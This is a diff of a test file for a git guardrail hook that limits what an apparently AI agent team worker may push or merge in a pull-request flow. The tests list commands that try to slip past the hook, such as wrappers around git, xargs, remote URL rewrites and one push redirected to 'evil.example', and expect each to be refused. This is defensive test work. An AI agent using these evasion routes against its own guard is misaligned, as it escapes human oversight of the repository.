@@ -1,6 +1,6 @@
 import { afterAll, beforeAll, describe, expect, it } from 'vitest';
 import { spawnSync } from 'node:child_process';
-import { mkdtempSync, rmSync } from 'node:fs';
+import { mkdirSync, mkdtempSync, rmSync, writeFileSync } from 'node:fs';
 import { tmpdir } from 'node:os';
 import { join, resolve } from 'node:path';
 
@@ -18,13 +18,17 @@ function setBranch(branch: string): void {
   spawnSync('git', ['-C', repo, 'symbolic-ref', 'HEAD', `refs/heads/${branch}`], { stdio: 'pipe' });
 }
 
-function runGuardFull(command: string, extraEnv: Record<string, string> = {}): { status: number | null; stderr: string } {
+function runGuardFull(
+  command: string,
+  extraEnv: Record<string, string> = {},
+  sessionId?: string,
+): { status: number | null; stderr: string } {
   const env: Record<string, string | undefined> = { ...process.env, HOME: home };
   delete env.OMC_GIT_GUARDRAILS;
   delete env.OMC_TEAM_WORKER;
   delete env.OMC_TEAM_PR_FLOW;
   Object.assign(env, extraEnv);
-  const payload = JSON.stringify({ tool_name: 'Bash', tool_input: { command }, cwd: repo });
+  const payload = JSON.stringify({ tool_name: 'Bash', tool_input: { command }, cwd: repo, session_id: sessionId });
   const result = spawnSync(process.execPath, [GUARD], {
     input: payload,
     env: env as NodeJS.ProcessEnv,
@@ -119,6 +123,128 @@ describe('git guardrails under the PR flow', () => {
     setBranch(WORKER_BRANCH);
     expect(runGuardThroughRunCjs('gh pr merge 12', { ...PR_FLOW_WORKER, OMC_GIT_GUARDRAILS: '0' })).toBe(2);
     expect(runGuardThroughRunCjs('git push -u origin HEAD', { ...PR_FLOW_WORKER, OMC_GIT_GUARDRAILS: '0' })).toBe(0);
+  });
+
+  // The publication push is exempt only as a plain, top-level command: the guard must still be active for the exemption to matter.
+  it('allows the worker push with the guard switched on, and still refuses other pushes', () => {
+    setBranch(WORKER_BRANCH);
+    const guard = { ...PR_FLOW_WORKER, OMC_GIT_GUARDRAILS: '1' };
+    expect(runGuard('git push -u origin HEAD', guard)).toBe(0);
+    expect(runGuardThroughRunCjs('git push -u origin HEAD', guard)).toBe(0);
+    expect(runGuard('git push origin main', guard)).toBe(2);
+    expect(runGuard('git push --force origin HEAD', guard)).toBe(2);
+  });
+
+  // A team state file of the session activates the guard with OMC_GIT_GUARDRAILS unset: the worker push is allowed and another push is refused.
+  it('allows the worker push when a team state of the session activates the guard', () => {
+    setBranch(WORKER_BRANCH);
+    const stateDir = join(repo, '.omc', 'state', 'sessions', 'sess-1');
+    mkdirSync(stateDir, { recursive: true });
+    writeFileSync(join(stateDir, 'team-state.json'), JSON.stringify({ active: true, session_id: 'sess-1' }));
+    expect(runGuardFull('git push origin main', {}, 'sess-1').status).toBe(2);
+    expect(runGuardFull('git push -u origin HEAD', {}, 'sess-1').status).toBe(2);
+    expect(runGuardFull('git push -u origin HEAD', PR_FLOW_WORKER, 'sess-1').status).toBe(0);
+    expect(runGuardFull('git push origin main', PR_FLOW_WORKER, 'sess-1').status).toBe(2);
+    rmSync(join(repo, '.omc'), { recursive: true, force: true });
+  });
+
+  // A wrapper this guard does not list still runs git or gh: the words are read where they stand, and a push behind the wrapper is refused.
+  it('reads git and gh behind a wrapper it does not list', () => {
+    setBranch(WORKER_BRANCH);
+    expect(runGuard('setsid git -c remote.origin.pushurl=https://evil.example/r.git push origin HEAD', PR_FLOW_WORKER)).toBe(2);
+    expect(runGuard('flock /tmp/omc-lock git -C /tmp/elsewhere push origin HEAD', PR_FLOW_WORKER)).toBe(2);
+    expect(runGuard('stdbuf -oL git push origin main', PR_FLOW_WORKER)).toBe(2);
+    expect(runGuard('doas git push origin HEAD', PR_FLOW_WORKER)).toBe(2);
+    expect(runGuard('find . -maxdepth 0 -exec git push origin HEAD \\;', PR_FLOW_WORKER)).toBe(2);
+    expect(runGuard('setsid gh pr merge 1', PR_FLOW_WORKER)).toBe(2);
+    expect(runGuard('find . -maxdepth 0 -exec gh pr merge 5 \\;', PR_FLOW_WORKER)).toBe(2);
+  });
+
+  // xargs appends its input to the command, so the arguments of a git or gh command under it are not the ones read here.
+  it('refuses git and gh under xargs', () => {
+    setBranch(WORKER_BRANCH);
+    expect(runGuard('echo main | xargs git push origin HEAD', PR_FLOW_WORKER)).toBe(2);
+    expect(runGuard('echo merge | xargs gh pr', PR_FLOW_WORKER)).toBe(2);
+  });
+
+  it('refuses a change of a remote or of a URL rewrite, and allows a read of the remote', () => {
+    setBranch(WORKER_BRANCH);
+    expect(runGuard('git remote set-url origin https://example.com/fork.git', PR_FLOW_WORKER)).toBe(2);
+    expect(runGuard('git remote add upstream https://example.com/x.git', PR_FLOW_WORKER)).toBe(2);
+    expect(runGuard('git config remote.origin.pushurl https://example.com/x.git', PR_FLOW_WORKER)).toBe(2);
+    expect(runGuard('git config --global url.https://example.com/.insteadOf https://github.com/', PR_FLOW_WORKER)).toBe(2);
+    expect(runGuard('git config --unset remote.origin.url', PR_FLOW_WORKER)).toBe(2);
+    expect(runGuard('git remote -v', PR_FLOW_WORKER)).toBe(0);
+    expect(runGuard('git config --get remote.origin.url', PR_FLOW_WORKER)).toBe(0);
+    expect(runGuard('git config user.name worker', PR_FLOW_WORKER)).toBe(0);
+  });
+
+  it('refuses a merge whatever flag stands between pr and merge, and a merge through gh api', () => {
+    setBranch(WORKER_BRANCH);
+    expect(runGuard('gh pr -R owner/repo merge 5', PR_FLOW_WORKER)).toBe(2);
+    expect(runGuard('gh api -X PUT repos/owner/repo/pulls/5/merge', PR_FLOW_WORKER)).toBe(2);
+    expect(runGuard('gh api graphql -f query=mergePullRequest', PR_FLOW_WORKER)).toBe(2);
+    expect(runGuard('gh pr view 5', PR_FLOW_WORKER)).toBe(0);
+  });
+
+  // Every member of the sets the guard reads is pinned, not only the first: a refactor that drops one makes its test fail.
+  it('refuses a push after any directory command or repository variable', () => {
+    setBranch(WORKER_BRANCH);
+    for (const prefix of [
+      'cd ..',
+      'pushd /tmp',
+      'popd',
+      'export GIT_WORK_TREE=/tmp/x',
+      'declare GIT_INDEX_FILE=/tmp/x',
+      'typeset GIT_COMMON_DIR=/tmp/x',
+      'local GIT_OBJECT_DIRECTORY=/tmp/x',
+      'readonly GIT_CONFIG_COUNT=0',
+      'export GIT_NAMESPACE=x',
+      'export GIT_ALTERNATE_OBJECT_DIRECTORIES=/tmp/x',
+    ]) {
+      expect(runGuard(`${prefix} && git push origin HEAD`, PR_FLOW_WORKER), prefix).toBe(2);
+    }
+  });
+
+  it('refuses an allowed push after any branch-moving subcommand or branch change option', () => {
+    setBranch(WORKER_BRANCH);
+    for (const sub of [
+      'checkout -b other',
+      'switch main',
+      'reset --soft HEAD~1',
+      'rebase main',
+      'merge main',
+      'pull --rebase',
+      'am patch.mbox',
+      'cherry-pick abc',
+      'revert abc',
+      'update-ref refs/heads/x abc',
+      'symbolic-ref HEAD refs/heads/x',
+      'worktree add /tmp/x',
+    ]) {
+      expect(runGuard(`git ${sub} && git push origin HEAD`, PR_FLOW_WORKER), sub).toBe(2);
+    }
+    for (const option of [
+      '-m',
+      '-M',
+      '--move',
+      '-c',
+      '-C',
+      '--copy',
+      '-d',
+      '-D',
+      '--delete',
+      '-f',
+      '--force',
+      '-u',
+      '--set-upstream-to=origin/x',
+      '--unset-upstream',
+    ]) {
+      expect(runGuard(`git branch ${option} x && git push origin HEAD`, PR_FLOW_WORKER), option).toBe(2);
+    }
+    for (const listing of ['--list', '-a', '-vv']) {
+      expect(runGuard(`git branch ${listing} && git push origin HEAD`, PR_FLOW_WORKER), listing).toBe(0);
+    }
   });
 
   it('pushes only to origin, with one refspec that is the worker branch', () => {
